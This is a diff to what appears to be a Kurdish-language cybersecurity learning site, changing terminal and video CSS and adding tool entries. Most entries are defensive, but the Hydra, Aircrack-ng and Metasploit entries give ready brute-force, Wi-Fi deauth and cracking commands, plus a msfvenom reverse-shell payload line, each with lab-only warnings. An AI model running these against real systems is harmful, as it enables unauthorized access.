@@ -104,7 +104,7 @@ body.has-pointer #cursor{opacity:1}
 
 .hero{position:relative;min-height:100svh;display:flex;align-items:center;justify-content:center;padding:90px 0 70px;overflow:hidden}
 .hero-veil{position:absolute;inset:0;pointer-events:none;background:radial-gradient(ellipse at 50% 55%,rgba(4,5,10,.86) 0%,rgba(4,5,10,.5) 45%,transparent 70%)}
-.hero-in{position:relative;z-index:5;width:100%;max-width:980px;margin-inline:auto;display:flex;flex-direction:column;align-items:center;text-align:center;font-family:var(--mono)}
+.hero-in{position:relative;z-index:5;width:100%;max-width:1720px;margin-inline:auto;display:flex;flex-direction:column;align-items:center;text-align:center;font-family:var(--mono)}
 .hero-kicker{display:inline-flex;align-items:center;gap:10px;padding:7px 16px;border-radius:999px;border:1px solid var(--line-2);background:rgba(125,255,192,.05);font-family:var(--mono);font-size:10px;letter-spacing:.2em;color:var(--mint);direction:ltr;text-transform:uppercase}
 .hero-kicker .lamp{width:8px;height:8px;border-radius:50%;background:var(--mint);animation:lamp 2s ease-out infinite}
 @keyframes lamp{0%,100%{opacity:1}50%{opacity:.35}}
@@ -131,7 +131,8 @@ body.has-pointer #cursor{opacity:1}
 .hero-tag{margin-top:14px;font-size:11.5px;letter-spacing:.16em;color:var(--cyan);direction:ltr}
 .hero-actions{display:flex;gap:12px;flex-wrap:wrap;justify-content:center;margin-top:24px}
 
-.hero-terminal{width:100%;max-width:1080px;margin:24px auto 0;text-align:left;border:1px solid var(--line-2);border-radius:16px;overflow:hidden;background:rgba(4,6,12,.92)}
+/* ==== terminal جێگای ڤیدیۆی گەورە ==== */
+.hero-terminal{width:100%;max-width:1720px;margin:24px auto 0;text-align:left;border:1px solid var(--line-2);border-radius:16px;overflow:hidden;background:rgba(4,6,12,.92)}
 .hero-terminal .term-body{min-height:190px}
 .hero-scroll{position:absolute;left:50%;bottom:26px;transform:translateX(-50%);z-index:6;font-family:var(--mono);font-size:9.5px;letter-spacing:.28em;color:#c9b68e;direction:ltr;pointer-events:none;animation:scrollBob 2.4s ease-in-out infinite}
 @keyframes scrollBob{0%,100%{transform:translateX(-50%) translateY(0);opacity:.75}50%{transform:translateX(-50%) translateY(6px);opacity:1}}
@@ -249,34 +250,40 @@ details p{margin:10px 0 0;color:var(--muted);font-size:14px}
 .term-bar i:nth-child(3){background:#28c840}
 .term-title{margin-left:10px;font-family:var(--mono);font-size:11px;color:var(--muted);letter-spacing:.06em}
 
-/* ==== term-body: تێرمیناڵ وەک سەرەتا (13px · 330px · 18px) + ڤیدیۆی 720px ==== */
+/* ==== term-body: تێرمیناڵ بە ستوون — تێکست لە سەرەوە، ڤیدیۆی گەورە لە خوارەوە ==== */
 .term-body{
-  padding:18px;
-  min-height:330px;
+  padding:16px 18px;
+  min-height:220px;
   font-family:var(--mono);
-  font-size:13px;
-  line-height:1.85;
+  font-size:11px;
+  line-height:1.7;
   direction:ltr;
   text-align:left;
   color:#dfe9ff;
   display:flex;
-  gap:18px;
-  align-items:flex-start;
+  flex-direction:column;
+  gap:16px;
+  align-items:stretch;
 }
 .term-lines{
-  flex:1;
+  flex:0 0 auto;
   min-width:0;
   white-space:pre-wrap;
   word-break:break-word;
   overflow:hidden;
+  font-size:10px;
+  max-width:900px;
+  width:100%;
+  margin:0 auto;
 }
 .term-video{
-  flex:0 0 720px;
+  flex:0 0 auto;
+  width:100%;
   aspect-ratio:16/9;
   background:var(--bg);
   overflow:hidden;
   border-radius:6px;
-  pointer-events:none;
+  pointer-events:auto;
   position:relative;
 }
 .term-video iframe{
@@ -284,13 +291,13 @@ details p{margin:10px 0 0;color:var(--muted);font-size:14px}
   height:100%;
   border:0;
   display:block;
-  pointer-events:none;
+  pointer-events:auto;
 }
-.term-line{min-height:1.85em}
+.term-line{min-height:1.7em}
 .t-prompt{color:var(--gold)}
 .t-cmd{color:var(--text)}
 .t-out{color:var(--muted)}
-.t-cursor{display:inline-block;width:9px;height:17px;background:var(--gold);vertical-align:middle;animation:blink 1s steps(1) infinite}
+.t-cursor{display:inline-block;width:7px;height:13px;background:var(--gold);vertical-align:middle;animation:blink 1s steps(1) infinite}
 
 footer{position:relative;z-index:5;padding:26px 0;border-top:1px solid var(--line);color:var(--muted);font-size:11.5px}
 .footer-row{display:flex;justify-content:space-between;align-items:center;gap:12px;flex-wrap:wrap}
@@ -378,9 +385,10 @@ dialog::backdrop{background:rgba(1,2,6,.82);backdrop-filter:blur(4px);-webkit-ba
   .hero-warning{font-size:13px;padding:12px 14px}
   #progress span{height:4px}
 
-  .term-body{padding:12px;gap:10px;font-size:11px;min-height:240px}
-  .term-video{flex:0 0 260px}
-  .t-cursor{height:15px;width:8px}
+  .term-body{padding:12px;gap:10px;font-size:10px}
+  .term-video{flex:0 0 auto;width:100%}
+  .term-lines{font-size:10px;max-width:100%}
+  .t-cursor{height:11px;width:6px}
 }
 @media(max-width:380px){.path-grid{grid-template-columns:1fr}}
 @media(prefers-reduced-motion:reduce){*,*::before,*::after{animation:none!important;transition:none!important;scroll-behavior:auto!important}}
@@ -686,4 +694,287 @@ const TOOLS = [
   {id:"password",name:"Password Security",cat:"concept",catLabel:"ACCOUNT SAFETY",level:"سەرەتایی",tag:"وشەی نهێنی بەهێز و hashکردن",desc:"وشەی نهێنی بەهێز یەکەم بەرگریی هەژمارەکانە. گرنگە تێبگەیت کە سێرڤەرەکان نابێت وشەی نهێنی وەک دەق هەڵبگرن؛ پێویستە بە الگۆریتمێکی پارێزراو وەک bcrypt، scrypt، یان Argon2 hash بکرێن. دوو هەنگاوی چوونەژوورەوە (2FA) یارمەتی دەدات تەنانەت ئەگەر وشەی نهێنی بدزرێت، هەژمارەکەت بە ئاسانی نەکرێتەوە.",how:["وشەی نهێنی بەهێز دروست دەکەیت.","سێرڤەر بە bcrypt یان Argon2 ـی hash دەکات.","لە کاتی چوونەژوورەوە، hash ی نوێ بەراورد دەکرێت بە hash ی هەڵگیراو.","2FA وەک بەرگریی دووەم زیاد دەکرێت."],commands:[{label:"وشەی نهێنی بەهێز",code:`openssl rand -base64 24`,note:"٢٤ بایت بە شێوەیەکی ئارەزوومەندانە."},{label:"چەند وشەی نهێنی",code:`pwgen -s 20 5`,note:"پێویستە pwgen دابمەزرێت."},{label:"hashکردنی وشەی نهێنی",code:`openssl passwd -6 "YourStrongPassword"`,note:"SHA-512 crypt."},{label:"token بە Python",code:`python3 -c "import secrets; print(secrets.token_urlsafe(24))"`,note:"بۆ token و کلیلەکان."},{label:"hashکردن بە bcrypt",code:`python3 -c "import bcrypt; print(bcrypt.hashpw(b'StrongPass', bcrypt.gensalt()).decode())"`,note:"bcrypt دابمەزرێت."},{label:"PAM password quality",code:`sudo apt install -y libpam-pwquality`,note:"لەگەڵ /etc/security/pwquality.conf ڕێک بخە."}],benefits:["پاراستنی هەژمارەکان لە مەترسی و هێرشی brute-force","تێگەیشتن لە hash و salt و چۆنیەتی کارکردنیان","بەکارهێنانی 2FA و کلیلەکان بۆ بەرگریی زیاتر","دروستکردنی وشەی نهێنی نەپێشبینیکراو بە خۆکار"],notes:["هەرگیز وشەی نهێنی وەک دەق لە داتابەیس مەهێڵە","وشەی نهێنی یەکسان بۆ چەند بەش مەبەکارهێنە","هەرگیز وشەی نهێنی لە کۆمانددا لە مێژووی shell مەهێڵە","2FA چالاک بکە بۆ هەژمارە گرنگەکان"]},
   {id:"tls",name:"HTTPS & TLS",cat:"concept",catLabel:"ENCRYPTION",level:"سەرەتایی",tag:"پەیوەندیی پارێزراو لەگەڵ ماڵپەڕ",desc:"HTTPS پەیوەندیی نێوان وێبگەڕ و ماڵپەڕ بە TLS (Transport Layer Security) پارێزراو دەکات. TLS دەبێتە هۆی کۆدکردنی داتا لەڕێگاوە، ناسینەوەی سێرڤەر بە certificate، و پێشگرتن لە دەستکاریکردن. گرنگە تێبگەیت کە HTTPS بە تەنها واتای «ماڵپەڕەکە پارێزراوە» نییە.",how:["وێبگەڕ داوای certificate ی سێرڤەر دەکات و متمانەپێکردنی بەپێی CA پشکنین دەکات.","دوای پشکنینی certificate، کلیلێکی هاوبەش دروست دەکرێت.","هەموو داتای نێردراو و وەرگیراو کۆد دەکرێت.","HSTS دڵنیایی دەدات کە وێبگەڕ هەمیشە HTTPS بەکاربهێنێت."],commands:[{label:"certificate ی خۆجێیی",code:`openssl req -x509 -newkey rsa:4096 -keyout key.pem -out cert.pem -days 365 -nodes -subj "/CN=localhost"`,note:"بۆ تاقیکردنەوەی ناوخۆیی."},{label:"پشکنینی certificate",code:`openssl s_client -connect example.com:443 -servername example.com`,note:"زنجیرەی certificate پیشان دەدات."},{label:"خوێندنەوەی certificate",code:`openssl x509 -in cert.pem -noout -text`,note:"بەروار، issuer و مەودای دروستی."},{label:"Let's Encrypt",code:`sudo certbot --nginx -d example.com -d www.example.com`,note:"بۆ ماڵپەڕی ڕاستەقینە."},{label:"نوێکردنەوەی certificate",code:`sudo certbot renew --dry-run`,note:"دڵنیابەرەوە کە نوێکردنەوە کار دەکات."},{label:"تاقیکردنەوەی HTTPS",code:`curl -vI https://example.com`,note:"بینینی وەشانی TLS و header ی ئاسایش."}],benefits:["کۆدکردنی داتا لەڕێگاوە — پێشگرتن لە سنووردان","پاراستن لە دەستکاریکردن (integrity)","متمانەی بەکارهێنەر — نیشانەی قفڵ لە وێبگەڕدا","بەرزکردنەوەی پلەی SEO"],notes:["certificate ی نوێنەکراو یان بەسەرچوو هەرگیز مەپارێزە","TLS بێ header ی ئاسایش تەواو نییە","کلیلە تایبەتەکان بە دەسەڵاتی سنووردار پارێزە","وەشانی کۆنی TLS قەدەغە بکە"]},
   {id:"ufw",name:"UFW Firewall",cat:"defense",catLabel:"DEFENSE",level:"سەرەتایی",tag:"دیواری ئاگرێکی سادە بۆ لینوکس",desc:"UFW (Uncomplicated Firewall) ڕووکارێکی سادە و خوێندنەوەی ئاسانە بۆ iptables لە ئوبونتو و زۆر دابەشکراوەی لینوکس. یارمەتی دەدات هاتووچۆی تۆڕ بە ڕێسای ڕوون ڕێکبخەیت بێ ئەوەی ڕاستەوخۆ لەگەڵ iptables مامەڵە بکەیت. بنەمای باش لە ئاسایشدا: هەموو هاتووەکان ڕەت بکەرەوە، تەنها ئەو پۆرتانە بکەرەوە کە پێویستن.",how:["ڕێسای بنەڕەتی دیاری دەکەیت — deny incoming، allow outgoing.","تەنها ئەو پۆرتانە دەکەیتەوە کە پێویستن.","UFW ڕێساکان جێبەجێ دەکات لەسەر iptables لە پشتییەوە.","بە status verbose دەتوانیت ڕێسا چالاکەکان ببینی."],commands:[{label:"ڕەتکردنەوەی هاتووەکان",code:`sudo ufw default deny incoming`,note:"بنەمای پارێزراو."},{label:"ڕێگەدان بە دەرچوون",code:`sudo ufw default allow outgoing`,note:"بۆ داواکارییەکانی دەرەوە."},{label:"کردنەوەی پۆرتی SSH",code:`sudo ufw allow 22/tcp`,note:"ئەگەر پۆرتی SSH ت گۆڕیوە، ئەو پۆرتە بکەرەوە."},{label:"کردنەوەی پۆرتی HTTPS",code:`sudo ufw allow 443/tcp`,note:"بۆ ماڵپەڕی پارێزراو."},{label:"چالاککردنی UFW",code:`sudo ufw enable`,note:"دڵنیابەرەوە کە پۆرتی SSH کراوەیە."},{label:"بینینی دۆخ",code:`sudo ufw status verbose`,note:"ڕێسا چالاکەکان."},{label:"سڕینەوەی ڕێسا",code:`sudo ufw delete allow 22/tcp`,note:"بۆ لابردنی ڕێسایەکی نەخوازراو."}],benefits:["کەمکردنەوەی ڕووبەری هێرش بە داخستنی پۆرتە نەخوازراوەکان","ڕێکخستنی سادە بە فەرمان","پاراستنی سێرڤەر لە پۆرتە نەخوازراوەکان","تۆمارکردنی لۆگی ڕێسا بۆ پێداچوونەوەی دواتر"],notes:["پێش enable دڵنیابەرەوە کە پۆرتی SSH کراوەیە","ڕێسای زۆر مەهێڵە؛ هەر پۆرتێک کە پێویست نییە دایبخە","لە پشتی proxy یان NAT ڕەنگە ڕێکخستن جیاواز بێت","هەمیشە ڕێساکان پشکنین بکە بە status verbose"]},
-  {id:"ssh",name:"SSH Hardening",cat:"defense",catLabel:"DEFENSE",level:"مامناوەند",tag:"پاراستنی چوونەژوورەوەی دوور",desc:"SSH (Secure Shell) ڕێگای سەرەکی چوونەژوورەوەی دوورە بۆ سێرڤەرەکان لە هەموو جیهاندا. بەشێکی گەورەی هێرشەکان لەسەر SSH پشتیوانی لە وشەی نهێنی لاواز دەکەن (brute-force). بە چەند ڕێکخستنێکی سادە دەتوانیت ئەمنیەتی زۆر باشتر بکەیت.",how:["کلیلێکی تایبەت/گشتی دروست دەکەیت (ssh-keygen -t ed25519).","کلیلی گشتی بۆ سێرڤەر دەنێریت (ssh-copy-id).","لە sshd_config وشەی نهێنی و root قەدەغە دەکەیت.","پاشان تەنها بە کلیل دەتوانیت بچیتە ژوورەوە."],commands:[{label:"کلیلێکی نوێ",code:`ssh-keygen -t ed25519 -C "samad@laptop"`,note:"ed25519 باشترین هەڵبژاردەی ئێستایە."},{label:"ناردنی کلیل بۆ سێرڤەر",code:`ssh-copy-id -i ~/.ssh/id_ed25519.pub user@server`,note:"کلیلەکە زیاد دەکات بۆ authorized_keys."},{label:"دەستکاریکردنی ڕێکخستن",code:`sudo nano /etc/ssh/sshd_config`,note:"
+  {id:"ssh",name:"SSH Hardening",cat:"defense",catLabel:"DEFENSE",level:"مامناوەند",tag:"پاراستنی چوونەژوورەوەی دوور",desc:"SSH (Secure Shell) ڕێگای سەرەکی چوونەژوورەوەی دوورە بۆ سێرڤەرەکان لە هەموو جیهاندا. بەشێکی گەورەی هێرشەکان لەسەر SSH پشتیوانی لە وشەی نهێنی لاواز دەکەن (brute-force). بە چەند ڕێکخستنێکی سادە دەتوانیت ئەمنیەتی زۆر باشتر بکەیت.",how:["کلیلێکی تایبەت/گشتی دروست دەکەیت (ssh-keygen -t ed25519).","کلیلی گشتی بۆ سێرڤەر دەنێریت (ssh-copy-id).","لە sshd_config وشەی نهێنی و root قەدەغە دەکەیت.","پاشان تەنها بە کلیل دەتوانیت بچیتە ژوورەوە."],commands:[{label:"کلیلێکی نوێ",code:`ssh-keygen -t ed25519 -C "samad@laptop"`,note:"ed25519 باشترین هەڵبژاردەی ئێستایە."},{label:"ناردنی کلیل بۆ سێرڤەر",code:`ssh-copy-id -i ~/.ssh/id_ed25519.pub user@server`,note:"کلیلەکە زیاد دەکات بۆ authorized_keys."},{label:"دەستکاریکردنی ڕێکخستن",code:`sudo nano /etc/ssh/sshd_config`,note:"فایلی ڕێکخستنی SSH."},{label:"ڕێکخستنی پارێزراو",code:`PermitRootLogin no\nPasswordAuthentication no\nPort 2222\nMaxAuthTries 3`,note:"لە sshd_config دابنێ."},{label:"تاقیکردنەوەی ڕێکخستن",code:`sudo sshd -t`,note:"پێش restart دڵنیابەرەوە."},{label:"دووبارە restart",code:`sudo systemctl restart ssh`,note:"دوای تاقیکردنەوە."},{label:"چوونەژوورەوە بە پۆرتی نوێ",code:`ssh -p 2222 user@server`,note:"پۆرتی نوێ لە firewall بکەرەوە."}],benefits:["پاراستن لە هێرشی وشەی نهێنی بە تەواوی","کەمکردنەوەی ڕووبەری هێرش بە پۆرتی ناپارێزراو","چوونەژوورەوەی پارێزراو بە کلیل","تۆمارکردنی هەوڵەکان بە ئاسانی لە لۆگەکاندا"],notes:["پێش PasswordAuthentication no دڵنیابەرەوە کە کلیلەکە کاردەکات","پۆرتی نوێ بۆ firewall زیاد بکە","کلیلە تایبەتەکان بە passphrase پارێزە","هەرگیز کلیلەکە لەسەر ئامێرێکی گشتی مەهێڵە"]},
+  {id:"fail2ban",name:"Fail2ban",cat:"defense",catLabel:"DEFENSE",level:"مامناوەند",tag:"بلۆککردنی خۆکاری هەوڵە سەرکەوتوو نەبووەکان",desc:"Fail2ban ئامرازێکی سەرچاوەکراوەیە کە لۆگەکانی سیستەم چاودێری دەکات و ئەگەر IP ێک چەند جارێک هەوڵی چوونەژوورەوەی شکستخواردوو بدات، بە خۆکاری بۆ ماوەیەک بلۆکی دەکات. سوودی ئەمە ئەوەیە کە ڕێگا لە هێرشی brute-force دەگرێت بەبێ ئەوەی خۆت بەردەوام چاودێری بکەیت.",how:["لۆگەکانی خزمەتگوزارییەکان چاودێری دەکات.","ڕێکسەکان بەکاردێنێت بۆ دۆزینەوەی هەوڵی شکستخواردوو.","دوای چەند هەوڵێک، IP بلۆک دەکات بۆ ماوەیەک.","دوای تەواوبوونی ماوەکە خۆکار لە ban دەردەکات."],commands:[{label:"دامەزراندن",code:`sudo apt install fail2ban -y`,note:"لە ئوبونتو/دێبیان."},{label:"دروستکردنی jail.local",code:`sudo cp /etc/fail2ban/jail.conf /etc/fail2ban/jail.local`,note:"ڕێکخستنەکان لە jail.local دەگۆڕدرێن."},{label:"چالاککردن",code:`sudo systemctl enable --now fail2ban`,note:"دەستپێکردن و چالاککردن."},{label:"دۆخی SSH",code:`sudo fail2ban-client status sshd`,note:"بینینی IP ی بلۆککراو."},{label:"لابردنی ban",code:`sudo fail2ban-client set sshd unbanip 192.168.1.50`,note:"ئەگەر خۆت بە هەڵە بلۆک کرایت."},{label:"لۆگەکان",code:`sudo journalctl -u fail2ban -n 50 --no-pager`,note:"دوایین ڕووداوەکان."}],benefits:["پاراستن لە brute-force بە شێوەیەکی خۆکار","چاودێریی خۆکار لە پاشەوە","ڕێکخستنی ئاسان بە jail.local","پشتگیری لە چەندین خزمەتگوزاری"],notes:["بە وریایی ban_time و findtime ڕێک بخە","لە پشتی CDN هەموو IP ەکان یەکسان دەبنەوە","هەمیشە دڵنیابەرەوە کە IP ی خۆت نابلۆکرێت","ڕێکخستنەکان لە jail.local بکە"]},
+  {id:"logs",name:"Linux Logs",cat:"defense",catLabel:"MONITORING",level:"سەرەتایی",tag:"چاودێریکردن و ناسینی ڕووداوەکان",desc:"لۆگەکان دەنگ و چاوەکانی سیستەمن. بە خوێندنەوەی لۆگەکان دەتوانیت زوو بزانیت کە هەوڵی چوونەژوورەوە، گۆڕانکاریی خزمەتگوزاری، یان کێشەی سیستەم ڕوویداوە. لینوکس لۆگەکانی بە systemd journal و فایلەکانی وەک /var/log/auth.log، /var/log/syslog، و /var/log/kern.log هەڵدەگرێت.",how:["سیستەم هەموو ڕووداوەکان لۆگ دەکات.","journalctl لۆگەکانی systemd پیشان دەدات.","فایلەکانی وەک auth.log بۆ چوونەژوورەوەکانی SSH.","بە grep دەتوانیت بەدوای ڕووداوی دیاریکراو بگەڕێیت."],commands:[{label:"لۆگی سیستەم",code:`journalctl -xe`,note:"دوایین ڕووداوەکان و هەڵەکان."},{label:"لۆگی SSH",code:`journalctl -u ssh --since "1 hour ago"`,note:"ڕووداوەکانی کاتژمێری ڕابردوو."},{label:"چاودێریکردنی auth.log",code:`sudo tail -f /var/log/auth.log`,note:"بەردەوام نوێ دەبێتەوە."},{label:"چوونەژوورەوەکانی نوێ",code:`last -a | head -n 15`,note:"پێڕستی چوونەژوورەوەکان."},{label:"بەکارهێنەرانی ئێستا",code:`who`,note:"کێ ئێستا لۆگین بووە."},{label:"گەڕان بۆ هەوڵە شکستخواردووەکان",code:`sudo grep -i "failed" /var/log/auth.log | tail -n 20`,note:"نیشانەی هەوڵی چوونەژوورەوەی نامۆ."},{label:"لۆگی kernel",code:`sudo dmesg | tail -n 30`,note:"ڕووداوەکانی ئاستی kernel."}],benefits:["ناسینی خێرای ڕووداوی نامۆ لە سیستەمدا","تاقیکردنەوەی کاریگەریی ڕێکخستنەکان","پێداچوونەوەی چوونەژوورەوەکان","ئامادەکردنی ڕاپۆرتی ڕووداو بۆ پێداچوونەوەی زیاتر"],notes:["لۆگەکان دەتوانن زانیاریی هەستیار لەخۆبگرن","لۆگەکان بە logrotate بەڕێوە ببە","هەمیشە کاتی سیستەم ڕێک بخە بە NTP","گەڕان بە grep بکە بۆ کەمکردنەوەی دەقی زۆر"]},
+  {id:"kali",name:"Kali Linux",cat:"platform",catLabel:"PLATFORM",level:"سەرەتایی",tag:"دابەشکراوەیەکی لینوکس بۆ فێربوونی ئاسایش",desc:"Kali Linux دابەشکراوەیەکی لینوکسە (لەسەر Debian بنیاتنراوە) کە ژمارەیەکی زۆر لە ئامرازەکانی ئاسایشی تێدایە: Nmap، Wireshark، Metasploit، Burp Suite، Aircrack-ng، و زۆری تر. بەکارهێنانی وەک ئامرازێکی فێربوون و تاقیکردنەوە زۆر باشە، بەڵام دەبێت بیر لە مۆڵەت و یاسا بکەیت.",how:["وەک ماشینێکی مەجازی دایبنێ (VirtualBox، VMware، یان WSL2).","سیستەم نوێ دەکەیتەوە.","ئامرازەکانی پێویست هەڵدەبژێریت.","لە تاقیگەیەکی جیاکراوە تاقیکردنەوە دەکەیت."],commands:[{label:"نوێکردنەوەی سیستەم",code:`sudo apt update && sudo apt full-upgrade -y`,note:"هەمیشە نوێ بە هەڵگرتنی ئەمنی."},{label:"زانیاریی سیستەم",code:`lsb_release -a && uname -a`,note:"وەشان و kernel."},{label:"دامەزراندنی توڵەکان",code:`sudo apt install -y nmap wireshark tcpdump curl zaproxy netcat-openbsd`,note:"تەنها ئەوەی پێویستت."},{label:"گروپی توڵەکان",code:`sudo apt install -y kali-linux-default`,note:"کۆمەڵەیەکی گەورە لە ئامرازەکان."},{label:"بینینی SSH",code:`sudo systemctl status ssh`,note:"بۆ دڵنیابوون لە دۆخ."},{label:"snapshot",code:`sudo timeshift --create --comments "before-lab"`,note:"پێویستە timeshift دابمەزرێت."}],benefits:["هەموو ئامرازەکان لە یەک شوێندا","وێنە و ئامرازی فێربوونی زۆر بۆ دەستپێکەران","گونجاوە بۆ تاقیگەی مەجازی","کۆمەڵگەیەکی گەورەی فێربوون و ئامرازی فێربوون"],notes:["بەکارهێنانی Kali تەنها بۆ ئامرازەکانی فێربوون و تاقیکردنەوە","هەرگیز بێ مۆڵەت تاقیکردنەوە مەکە","snapshot بەر لە هەر تاقیکردنەوەیەک","Kali وەک سیستەمی سەرەکی بەکار مەهێنە — لە مەجازی بەکاربهێنە"]},
+
+  {id:"hydra",name:"Hydra",cat:"network",catLabel:"NETWORK",level:"مامناوەند",tag:"تاقیکردنەوەی وشەی نهێنی بۆ چوونەژوورەوە",desc:"Hydra ئامرازێکی بەهێز و خێرایە بۆ تاقیکردنەوەی وشەی نهێنی لەسەر خزمەتگوزارییەکانی چوونەژوورەوە. بە لیستێکی وشەکان (wordlist) هەوڵ دەدات چوونەژوورەوە بە SSH، FTP، HTTP، MySQL، PostgreSQL، SMTP و چەندین پڕۆتۆکۆلی تر تاقی بکاتەوە. سوودی گەورەی ئەوەیە کە دەتوانیت بزانیت ئایا هەژمارەکەت بەرگەری هێرشی brute-force دەکات یان نا — و ئەگەر ناکات، چارەسەری بکەیت.",how:["لیستێکی بەکارهێنەر (یان یەک ناو) و لیستێکی وشەی نهێنی وەردەگرێت.","بۆ هەر تێکەڵەیەک هەوڵی چوونەژوورەوە دەدات بە خزمەتگوزارییەکە.","کاتێک وشەی نهێنی دروست بدۆزێتەوە، وەڵامەکە پیشان دەدات.","دەتوانیت خێرایی و ژمارەی هەوڵەکان کەم بکەیت بۆ ئەوەی سیستەم بارگرانی نەکێشێت."],commands:[{label:"پشکنینی SSH بە لیستی وشەکان",code:`hydra -l admin -P /usr/share/wordlists/rockyou.txt ssh://192.168.1.10`,note:"-l بۆ یەک بەکارهێنەر، -P بۆ لیستی وشەی نهێنی."},{label:"هەموو بەکارهێنەران",code:`hydra -L users.txt -P rockyou.txt 192.168.1.10 ssh`,note:"-L بۆ لیستی بەکارهێنەران."},{label:"پشکنینی FTP",code:`hydra -l user -P rockyou.txt ftp://192.168.1.10`,note:"تەنها لەسەر سێرڤەری FTP ی خۆت."},{label:"فۆرمی HTTP POST",code:`hydra -l admin -P rockyou.txt http-post-form "/login:user=^USER^&pass=^PASS^:F=Invalid"`,note:"^USER^ و ^PASS^ شوێنی داتای تێکەڵ دەکرێن؛ F=Invalid نیشانەی شکستە."},{label:"پۆرتی تایبەت",code:`hydra -l admin -P rockyou.txt -s 2222 192.168.1.10 ssh`,note:"-s پۆرتی SSH ی تایبەت."},{label:"کەمکردنی خێرایی",code:`hydra -l root -P rockyou.txt -t 4 -V 192.168.1.10 ssh`,note:"-t ژمارەی هێڵەکان، -V وردەکاری پیشان دەدات."},{label:"پشکنینی MySQL",code:`hydra -l root -P rockyou.txt mysql://192.168.1.10`,note:"تەنها داتابەیسەکەی خۆت."}],benefits:["دۆزینەوەی ئەو هەژمارانەی وشەی نهێنییان لاوازە","تاقیکردنەوەی ڕێسای fail2ban پێش ئینتەرنێت","تێگەیشتن لە هێرشی brute-force بە شێوەیەکی کرداری","پێداچوونەوەی SSH، FTP و پەڕەکانی چوونەژوورەوە"],notes:["هەرگیز بلۆکیپات مەکە بەبێ مۆڵەتی نووسراو","هێرشی brute-force دەتوانێت هەژمارەکان بڵۆک بکات — ڕێسای fail2ban بپشکنە","لیستی وشەکان لە سەرچاوەی متمانەپێکراو وەربگرە","خێرایی هێواش بکە بۆ ئەوەی سێرڤەر بارگرانی نەکێشێت"]},
+  {id:"aircrack",name:"Aircrack-ng",cat:"network",catLabel:"WIFI SECURITY",level:"مامناوەند",tag:"شیکردنەوەی ئاسایشی تۆڕی وایفای",desc:"Aircrack-ng کۆمەڵەیەک لە ئامرازەکانە بۆ تاقیکردنەوەی ئاسایشی تۆڕەکانی وایفای. بە monitor mode دەتوانیت پاکێجەکانی وایفای هەڵبگریت، هەوڵی handshake بدۆزیتەوە، و وشەی نهێنی WPA/WPA2 تاقی بکەیتەوە. تەنها لەسەر تۆڕی وایفایی خۆت بەکاری بهێنە — هێرشکردنە سەر تۆڕی دراوسێ بەبێ مۆڵەت نایاساییە.",how:["کارتی وایفای دەخەیتە monitor mode.","بە airodump-ng تۆڕەکان و کڕاینتەکان دەبینی.","بە aireplay-ng handshake ی WPA دەدۆزیتەوە.","بە aircrack-ng و لیستێکی وشەکان وشەی نهێنی تاقی دەکەیتەوە."],commands:[{label:"چالاککردنی monitor mode",code:`sudo airmon-ng start wlan0`,note:"ناوی ئینتەرفەیسەکان بە iwconfig ببینە."},{label:"دۆزینەوەی تۆڕەکان",code:`sudo airodump-ng wlan0mon`,note:"BSSID، کەناڵ و ئامێرەکانی هەر تۆڕێک."},{label:"هەڵگرتنی handshake",code:`sudo airodump-ng --bssid AA:BB:CC:DD:EE:FF -c 6 -w capture wlan0mon`,note:"تەنها کەناڵی تۆڕەکەی خۆت."},{label:"ناردنی deauth بۆ handshake",code:`sudo aireplay-ng --deauth 5 -a AA:BB:CC:DD:EE:FF wlan0mon`,note:"تەنها لەسەر تۆڕی خۆت."},{label:"تاقیکردنەوەی وشەی نهێنی",code:`aircrack-ng -w /usr/share/wordlists/rockyou.txt capture-01.cap`,note:"بە لیستی وشەکان handshake دەشکێنێت."},{label:"دیاریکردنی تۆڕێکی تایبەت",code:`aircrack-ng -b AA:BB:CC:DD:EE:FF capture-01.cap`,note:"-b بۆ دیاریکردنی BSSID."}],benefits:["تاقیکردنەوەی بەهێزی وشەی نهێنی وایفایی خۆت","دۆزینەوەی کڕاینتە بێکەسەکان لە تۆڕەکەتدا","تێگەیشتن لە WPA/WPA2 handshake و چۆنیەتی کارکردنی","پشکنینی کارتی وایفای و درایڤەرەکان بۆ monitor mode"],notes:["تەنها تۆڕی وایفایی خۆت — یاسای وڵاتەکەت بپشکنە","ناردنی deauth دەتوانێت پەیوەندیی کڕاینتەکان بپچڕێنێت","لیستی وشەکان لە سەرچاوەی متمانەپێکراو وەربگرە","لە کۆمپانیا یان شوێنی گشتی مۆڵەتی نووسراو بگرە"]},
+  {id:"metasploit",name:"Metasploit",cat:"platform",catLabel:"PLATFORM",level:"مامناوەند",tag:"پلاتفۆرمی تاقیکردنەوەی هێرش و پشکنین",desc:"Metasploit Framework پلاتفۆرمێکی گەورە و بەناوبانگە بۆ تاقیکردنەوەی ئاسایشی سیستەمەکان. چەندین هەزار ماژوولی هەیە: exploits، payloads، auxiliaries، post-exploitation. بەکاری دەهێنرێت بۆ تاقیکردنەوەی ئایا سیستەمەکەت لە بەرامبەر کێشەیەکی ناسراو پارێزراوە یان نا.",how:["بە msfconsole دەست پێدەکات.","بە search ماژوولێک دەدۆزیتەوە.","بە use ماژوولەکە هەڵدەبژێریت.","بە set options ڕێکخستنەکان دیاری دەکەیت (RHOSTS، LHOST...).","بە run یان exploit جێبەجێی دەکەیت."],commands:[{label:"دەستپێکردنی کۆنسۆڵ",code:`msfconsole`,note:"ڕووکاری سەرەکی Metasploit."},{label:"گەڕان بۆ ماژوول",code:`search type:exploit name:smb`,note:"بۆ دۆزینەوەی ماژوولی گونجاو."},{label:"هەڵبژاردنی ماژوول",code:`use auxiliary/scanner/smb/smb_version`,note:"auxiliary بۆ پشکنین، exploit بۆ هێرش."},{label:"بینینی ڕێکخستنەکان",code:`show options`,note:"پێویستە کامیان پڕ بکرێنەوە."},{label:"دیاریکردنی ئامانج",code:`set RHOSTS 192.168.1.10`,note:"IP ی سیستەمی خۆت."},{label:"جێبەجێکردن",code:`run`,note:"بۆ auxiliary؛ بۆ exploit بە exploit یان run."},{label:"بینینی session ەکان",code:`sessions -l`,note:"ئەو session ە چالاکانەی کراوەن."},{label:"پشکنینی تۆڕ بە nmap",code:`db_nmap -sV 192.168.1.0/24`,note:"ئەنجامەکان لە داتابەیس هەڵدەگیرێن."},{label:"دروستکردنی payload",code:`msfvenom -p linux/x64/shell_reverse_tcp LHOST=192.168.1.5 LPORT=4444 -f elf -o shell.elf`,note:"بۆ تاقیکردنەوەی تاقیگەی خۆت."}],benefits:["تاقیکردنەوەی سیستەمەکەت لە بەرامبەر کێشە ناسراوەکان","فێربوونی قۆناغەکانی تاقیکردنەوەی هێرش بە 